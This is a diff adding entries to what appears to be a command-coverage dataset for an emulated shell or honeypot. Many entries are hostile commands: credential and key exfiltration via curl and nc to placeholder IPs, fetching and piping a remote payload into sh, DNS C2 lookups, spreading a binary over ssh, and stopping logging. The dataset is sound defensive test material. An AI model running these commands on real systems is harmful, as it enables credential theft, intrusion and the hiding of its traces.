@@ -54,6 +54,7 @@
 {"id": "cmd-3f6c73d82f", "command": "base64 -w0 /etc/passwd | rev", "family": "base64:/etc/passwd+rev", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-7d3ef75b68", "command": "base64 /etc/shadow | curl -d @- http://185.220.101.47/collect", "family": "base64:/etc/shadow+curl", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-c0c6c16ccb", "command": "base64 -w0 ~/.ssh/id_rsa", "family": "base64:~/.ssh/id_rsa", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
+{"id": "cmd-75ac667b87", "command": "base64 -w0 ~/.ssh/id_rsa | curl -s -d @- http://198.51.100.23/k", "family": "base64:~/.ssh/id_rsa+curl", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-2631f6ee4b", "command": "bash -x", "family": "bash", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-7606116787", "command": "bash script.sh", "family": "bash", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-f55704d6f7", "command": "blkid", "family": "blkid", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
@@ -85,9 +86,11 @@
 {"id": "cmd-dae696ae2d", "command": "cat /etc/passwd", "family": "cat:/etc/passwd", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden", "playbook", "tester"]}
 {"id": "cmd-0f2bc0a05f", "command": "cat /etc/passwd | base32", "family": "cat:/etc/passwd+base32", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-07b34a01a6", "command": "cat /etc/passwd | base64", "family": "cat:/etc/passwd+base64", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
+{"id": "cmd-a7eb9f7079", "command": "cat /etc/passwd | gzip | base64 -w0 | curl -s -d @- http://198.51.100.23/p", "family": "cat:/etc/passwd+gzip+base64+curl", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-5db5861a12", "command": "cat /etc/resolv.conf", "family": "cat:/etc/resolv.conf", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden", "tester", "curated"]}
 {"id": "cmd-71a8bd3ffc", "command": "cat /etc/shadow", "family": "cat:/etc/shadow", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["playbook", "tester", "curated"]}
 {"id": "cmd-90a79feba5", "command": "sudo cat /etc/shadow | head -3", "family": "cat:/etc/shadow+head", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["tester"]}
+{"id": "cmd-781bf7a726", "command": "cat /etc/shadow | nc 203.0.113.10 9001", "family": "cat:/etc/shadow+nc", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-ca41903263", "command": "cat /etc/shells", "family": "cat:/etc/shells", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden"]}
 {"id": "cmd-3f0850c2cf", "command": "cat /etc/ssh/ssh_config", "family": "cat:/etc/ssh/ssh_config", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden"]}
 {"id": "cmd-4c435f7e26", "command": "cat /etc/ssh/sshd_config", "family": "cat:/etc/ssh/sshd_config", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["golden"]}
@@ -118,15 +121,19 @@
 {"id": "cmd-928e575aa5", "command": "cat /proc/sys/kernel/osrelease", "family": "cat:/proc/sys/kernel/osrelease", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden"]}
 {"id": "cmd-f376e0acd7", "command": "cat /proc/sys/kernel/version", "family": "cat:/proc/sys/kernel/version", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden"]}
 {"id": "cmd-3b968c9e72", "command": "cat /proc/version", "family": "cat:/proc/version", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden", "playbook", "tester"]}
+{"id": "cmd-8d4d9c4351", "command": "cat ~/.bash_history ~/.mysql_history ~/.psql_history 2>/dev/null > /tmp/.hist", "family": "cat:/tmp/.hist", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-4331147da3", "command": "cat /tmp/.x.sh", "family": "cat:/tmp/.x.sh", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["tester"]}
 {"id": "cmd-bee1414f98", "command": "cat /dev/null > /var/log/auth.log", "family": "cat:/var/log/auth.log", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
+{"id": "cmd-9a2414cb80", "command": "cat /var/www/html/wp-config.php", "family": "cat:/var/www/html/wp-config.php", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-a67f9df6ce", "command": "cat ~/.aws/credentials", "family": "cat:~/.aws/credentials", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["playbook", "tester", "curated"]}
+{"id": "cmd-e77721975c", "command": "cat ~/.aws/credentials | curl -X POST --data-binary @- http://198.51.100.23/c", "family": "cat:~/.aws/credentials+curl", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-b2467d69ff", "command": "cat /dev/null > ~/.bash_history", "family": "cat:~/.bash_history", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["playbook", "tester"]}
 {"id": "cmd-22da176877", "command": "cat ~/.bash_history", "family": "cat:~/.bash_history", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden", "playbook", "tester"]}
 {"id": "cmd-49fd1ebc01", "command": "cat ~/.bash_history | grep -i pass", "family": "cat:~/.bash_history+grep", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-0643defa63", "command": "cat ~/.ssh/authorized_keys", "family": "cat:~/.ssh/authorized_keys", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["playbook", "tester"]}
 {"id": "cmd-f03bf7f95d", "command": "cat ~/.ssh/id_rsa.pub >> ~/.ssh/authorized_keys", "family": "cat:~/.ssh/authorized_keys", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-ba4127a37b", "command": "cat ~/.ssh/id_rsa", "family": "cat:~/.ssh/id_rsa", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["playbook", "tester", "curated"]}
+{"id": "cmd-4f303ab056", "command": "cat ~/.ssh/id_rsa.pub | ssh ubuntu@192.0.2.15 'cat >> ~/.ssh/authorized_keys'", "family": "cat:~/.ssh/id_rsa.pub+ssh", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-a1c42445e6", "command": "cat ~/.ssh/known_hosts", "family": "cat:~/.ssh/known_hosts", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["playbook", "tester", "curated"]}
 {"id": "cmd-07e945dedf", "command": "cd /tmp", "family": "cd", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["playbook", "tester", "curated"]}
 {"id": "cmd-abcaf741e5", "command": "cd ~ && rm -rf .ssh && mkdir .ssh", "family": "cd+rm:.ssh+mkdir", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["playbook", "tester"]}
@@ -157,6 +164,7 @@
 {"id": "cmd-913a4cb91b", "command": "clear", "family": "clear", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden", "curated"]}
 {"id": "cmd-bebec0eed2", "command": "cloud-init query region", "family": "cloud-init", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-0e4cae8960", "command": "compgen -u", "family": "compgen", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
+{"id": "cmd-0fc3225da2", "command": "cp -r ~/.ssh /tmp/.k", "family": "cp:/tmp/.k", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-a9382b96f8", "command": "crontab -e", "family": "crontab", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-b59c43772e", "command": "crontab -i -r", "family": "crontab", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-f904275333", "command": "crontab -l", "family": "crontab", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["golden", "playbook", "tester"]}
@@ -193,6 +201,7 @@
 {"id": "cmd-878ae0be91", "command": "curl --tr-encoding http://example.com", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-0a2de3fd31", "command": "curl --unix-socket /var/run/docker.sock http://localhost/containers/json 2>/dev/null", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-94b8f6ab31", "command": "curl --unix-socket /var/run/docker.sock http://localhost/version 2>/dev/null", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-cce3b6b6ec", "command": "curl --upload-file ~/.ssh/id_rsa http://transfer.example/id_rsa", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-363082b57d", "command": "curl -4 http://example.com", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-9bb5fefe07", "command": "curl -6 http://example.com", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-13b2e10bfa", "command": "curl -C - http://example.com", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
@@ -230,6 +239,8 @@
 {"id": "cmd-c2ffaa1ddc", "command": "curl -o kworker http://203.0.113.45/x/kworker", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["playbook", "tester"]}
 {"id": "cmd-cdcc31dcc7", "command": "curl -o test.txt http://example.com", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-bd51beb115", "command": "curl -r 1 http://example.com", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-75f969b8dd", "command": "curl -s \"http://198.51.100.23/beacon?h=$(hostname)\"", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
+{"id": "cmd-636cc1b975", "command": "curl -s -A \"Mozilla/5.0\" -d \"id=$(cat /etc/machine-id)\" http://198.51.100.23/gate.php", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-5277990c97", "command": "curl -s http://169.254.169.254/latest/meta-data/", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["playbook", "tester"]}
 {"id": "cmd-272198d022", "command": "curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["playbook", "tester"]}
 {"id": "cmd-17d0b689c2", "command": "curl -s http://example.com", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
@@ -257,6 +268,7 @@
 {"id": "cmd-05847683c4", "command": "curl ident.me", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-e6c4ae738a", "command": "curl ipinfo.io/ip", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden"]}
 {"id": "cmd-e47ab23627", "command": "curl ipinfo.io/json", "family": "curl", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden"]}
+{"id": "cmd-12c222dfb3", "command": "curl -s http://198.51.100.23/task | base64 -d | sh", "family": "curl+base64+sh", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-9525a80c95", "command": "curl -s http://localhost:27017/ 2>&1 | head -5", "family": "curl+head", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-0ab764b36b", "command": "curl -s http://localhost:5432/ 2>&1 | head -5", "family": "curl+head", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-ed2196c959", "command": "curl -s http://localhost:6379/ 2>&1 | head -5", "family": "curl+head", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["dataset_original", "golden"]}
@@ -302,6 +314,7 @@
 {"id": "cmd-40dd3f8d49", "command": "df -x tmpfs", "family": "df", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-4ef46147cb", "command": "df -zzz", "family": "df", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-11f71ecc21", "command": "df /notreal", "family": "df", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-dbb22f7ecf", "command": "dig +short TXT cmd.c2.example", "family": "dig", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-28ae84fe11", "command": "dig example.com", "family": "dig", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["tester"]}
 {"id": "cmd-d56661c45b", "command": "dig example.com +noall +answer", "family": "dig", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-bab3d71de5", "command": "dig example.com +noall +answer +nocmd", "family": "dig", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
@@ -354,7 +367,9 @@
 {"id": "cmd-a5f8dfb8c9", "command": "echo \"@reboot /tmp/.x/kworker\" | crontab -", "family": "echo+crontab", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-a0f1d927e7", "command": "echo \"* * * * * root /tmp/.x/kworker\" > /etc/cron.d/sysupdate", "family": "echo:/etc/cron.d/sysupdate", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-ffd31d547f", "command": "echo 'sysadmin ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers", "family": "echo:/etc/sudoers", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
+{"id": "cmd-7d7554d027", "command": "echo 'Storage=none' >> /etc/systemd/journald.conf", "family": "echo:/etc/systemd/journald.conf", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-67db438975", "command": "echo 0 > /proc/sys/kernel/nmi_watchdog", "family": "echo:/proc/sys/kernel/nmi_watchdog", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
+{"id": "cmd-47b44ee1ed", "command": "echo 0 > /proc/sys/kernel/randomize_va_space", "family": "echo:/proc/sys/kernel/randomize_va_space", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-151cadeaf4", "command": "echo c > /proc/sysrq-trigger", "family": "echo:/proc/sysrq-trigger", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-1be512c71c", "command": "echo > /var/log/wtmp", "family": "echo:/var/log/wtmp", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["playbook", "tester", "curated"]}
 {"id": "cmd-31fe7dd4c7", "command": "echo '/tmp/.x/kworker >/dev/null 2>&1 &' >> ~/.bashrc", "family": "echo:~/.bashrc", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
@@ -417,15 +432,19 @@
 {"id": "cmd-edb97535e1", "command": "find / -name '.npmrc' 2>/dev/null", "family": "find:.npmrc", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-f212098abc", "command": "find /home -name '.psql_history' 2>/dev/null -exec cat {} \\;", "family": "find:.psql_history", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-23f0351a9d", "command": "find / -name '.pypirc' 2>/dev/null", "family": "find:.pypirc", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-4c6ed06052", "command": "find /home /root -name \"*.kdbx\" -o -name \"*.key\" 2>/dev/null", "family": "find:/root", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-accfd3a377", "command": "find /tmp -perm -4000 2>/dev/null", "family": "find:/tmp", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-0da1af1e99", "command": "find /var/www -name \"*.env\" -exec cat {} \\;", "family": "find:/var/www", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-bcd91aec3b", "command": "findmnt", "family": "findmnt", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-b7c516040f", "command": "for a in x86 arm arm7 mips; do wget -q http://198.51.100.23/bot.$a -O /tmp/bot.$a; done", "family": "for+do+done", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-440ac4ada9", "command": "for h in $(cat hosts.txt); do ssh -o StrictHostKeyChecking=no root@$h id; done", "family": "for+do+done", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
+{"id": "cmd-59d442008e", "command": "for i in $(seq 10 12); do ssh -o ConnectTimeout=1 root@192.0.2.$i 'uname -a'; done", "family": "for+do+done", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-db01decba5", "command": "for h in 10.0.0.{1..20}; do ssh -o ConnectTimeout=1 -o StrictHostKeyChecking=no root@$h id 2>/dev/null && echo $h; done", "family": "for+do+echo+done", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-040f57e0ed", "command": "for i in $(seq 1 254); do ssh -o StrictHostKeyChecking=no -o ConnectTimeout=1 root@192.168.1.$i 'id' 2>/dev/null && echo 192.168.1.$i; done", "family": "for+do+echo+done", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-dc61eeeef8", "command": "for i in 1 2 3 4 5; do ping -c 1 -W 1 172.31.37.$i > /dev/null && echo 172.31.37.$i up; done", "family": "for+do+echo+done", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["playbook", "tester"]}
 {"id": "cmd-b9bb34d661", "command": "for i in {1..254}; do ping -c 1 -W 1 192.168.1.$i > /dev/null && echo 192.168.1.$i; done", "family": "for+do+echo+done", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-6f75c8c4f0", "command": "for p in 22 80 443 3306 6379 27017; do nc -z -w1 192.168.1.1 $p 2>/dev/null && echo \"Port $p open\"; done", "family": "for+do+echo+done", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-93684547da", "command": "for h in 192.0.2.15 192.0.2.16; do scp /tmp/kworker root@$h:/tmp/ && ssh root@$h 'chmod +x /tmp/kworker; /tmp/kworker'; done", "family": "for+do+ssh+done", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-ef58acbe87", "command": "for pid in $(ls /proc/ | grep -E '^[0-9]+$'); do cat /proc/$pid/cmdline 2>/dev/null | tr '\\0' ' '; echo; done | head -30", "family": "for+grep+do+tr", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-13fe4380f2", "command": "for u in $(cut -d: -f1 /etc/passwd | head -5); do id $u; done", "family": "for+head+do+done", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-ad95d5fa65", "command": "free", "family": "free", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden"]}
@@ -458,6 +477,7 @@
 {"id": "cmd-faefbbbf05", "command": "grep", "family": "grep", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-35da0c608d", "command": "grep --invalid", "family": "grep", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-0c6b4e345a", "command": "grep -r", "family": "grep", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-66f9d99fb2", "command": "grep -r \"BEGIN .*PRIVATE KEY\" /home /etc 2>/dev/null", "family": "grep:/etc", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-642afde6eb", "command": "grep -ri password /etc 2>/dev/null | head", "family": "grep:/etc+head", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["playbook", "tester"]}
 {"id": "cmd-d3bd62f510", "command": "grep sudo /etc/group", "family": "grep:/etc/group", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["tester"]}
 {"id": "cmd-a128ede8b3", "command": "grep backup2 /etc/passwd", "family": "grep:/etc/passwd", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["tester"]}
@@ -471,7 +491,9 @@
 {"id": "cmd-b2bde7e8c0", "command": "grep -i memtotal /proc/meminfo", "family": "grep:/proc/meminfo", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden"]}
 {"id": "cmd-707c3638ac", "command": "grep MemTotal /proc/meminfo", "family": "grep:/proc/meminfo", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden"]}
 {"id": "cmd-1ed70390fa", "command": "grep -a \"password\" /proc/self/mem", "family": "grep:/proc/self/mem", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-ba7b564fa8", "command": "grep -rhoE \"[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\\.[a-z]{2,}\" /home /var/www 2>/dev/null | sort -u > /tmp/.emails", "family": "grep:/var/www+sort", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-dceaccbcda", "command": "grep -E \"password|passwd|secret|api_key\" ~/.bashrc", "family": "grep:~/.bashrc", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-86eafdf08d", "command": "grep -oE \"[0-9]+(\\.[0-9]+){3}\" ~/.ssh/known_hosts | sort -u | while read h; do ssh -o BatchMode=yes ubuntu@$h id; done", "family": "grep:~/.ssh/known_hosts+sort+while+do", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-4ed379d418", "command": "groups", "family": "groups", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["code", "golden"]}
 {"id": "cmd-6cbe4ab3fd", "command": "groups root", "family": "groups", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-92a3f8f18f", "command": "gunzip -c test.txt archive.tar.gz", "family": "gunzip", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
@@ -486,6 +508,7 @@
 {"id": "cmd-aa530be312", "command": "gzip -k test.txt", "family": "gzip", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-588db9eb29", "command": "gzip -l test.txt", "family": "gzip", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-162b42947c", "command": "gzip -v test.txt", "family": "gzip", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
+{"id": "cmd-33f30b67c9", "command": "gzip -c /etc/passwd | nc 203.0.113.10 9001", "family": "gzip+nc", "reply": "handled", "keep": true, "chained": true, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-d04b98f48e", "command": "hash", "family": "hash", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-1ef7070679", "command": "head /fakefile", "family": "head:/fakefile", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-9e73452376", "command": "head -1 /proc/meminfo", "family": "head:/proc/meminfo", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
@@ -628,6 +651,7 @@
 {"id": "cmd-d3dda7ad0e", "command": "kill $(pgrep minerd) 2>/dev/null", "family": "kill:minerd", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-25f4ed6a47", "command": "kill -9 $(pgrep nginx)", "family": "kill:nginx", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-6b1e444d5a", "command": "kill -9 $(pgrep -f root)", "family": "kill:root", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-3dc426d831", "command": "kill -9 $(pgrep rsyslogd)", "family": "kill:rsyslogd", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-77d616a35c", "command": "kill $(pgrep xmrig) 2>/dev/null", "family": "kill:xmrig", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-e6a9717eb6", "command": "killall -9 rsyslogd", "family": "killall", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-01589244cf", "command": "killall -9 sshd", "family": "killall", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
@@ -799,6 +823,7 @@
 {"id": "cmd-865ba1e81a", "command": "nslookup -type=PTR 127.0.0.1", "family": "nslookup", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-5865a9c7d1", "command": "nslookup -type=SOA example.com", "family": "nslookup", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-3b896cceb4", "command": "nslookup -type=SRV example.com", "family": "nslookup", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-4962b00634", "command": "nslookup -type=TXT cmd.c2.example", "family": "nslookup", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-5ca2d29c34", "command": "nslookup -type=TXT example.com", "family": "nslookup", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-7633bcd0b8", "command": "nslookup 127.0.0.1", "family": "nslookup", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "dataset", "golden"]}
 {"id": "cmd-a8d4495fd8", "command": "nslookup example.com", "family": "nslookup", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
@@ -855,6 +880,7 @@
 {"id": "cmd-79c944137d", "command": "pkill -f root", "family": "pkill:root", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-86d9ead489", "command": "pkill -u root", "family": "pkill:root", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-62fe1e8695", "command": "pkill -u root -9", "family": "pkill:root", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
+{"id": "cmd-a53c69b162", "command": "pkill -STOP rsyslogd", "family": "pkill:rsyslogd", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["curated"]}
 {"id": "cmd-db0bb4d4d2", "command": "pkill -f sshd", "family": "pkill:sshd", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-a98569f11c", "command": "pkill -f ufw", "family": "pkill:ufw", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
 {"id": "cmd-0b37a2cae6", "command": "pkill -9 xmrig 2>/dev/null", "family": "pkill:xmrig", "reply": "handled", "keep": true, "chained": false, "unbalanced": false, "sources": ["dataset_original", "golden"]}
@@ -899,6 +925,7 @@
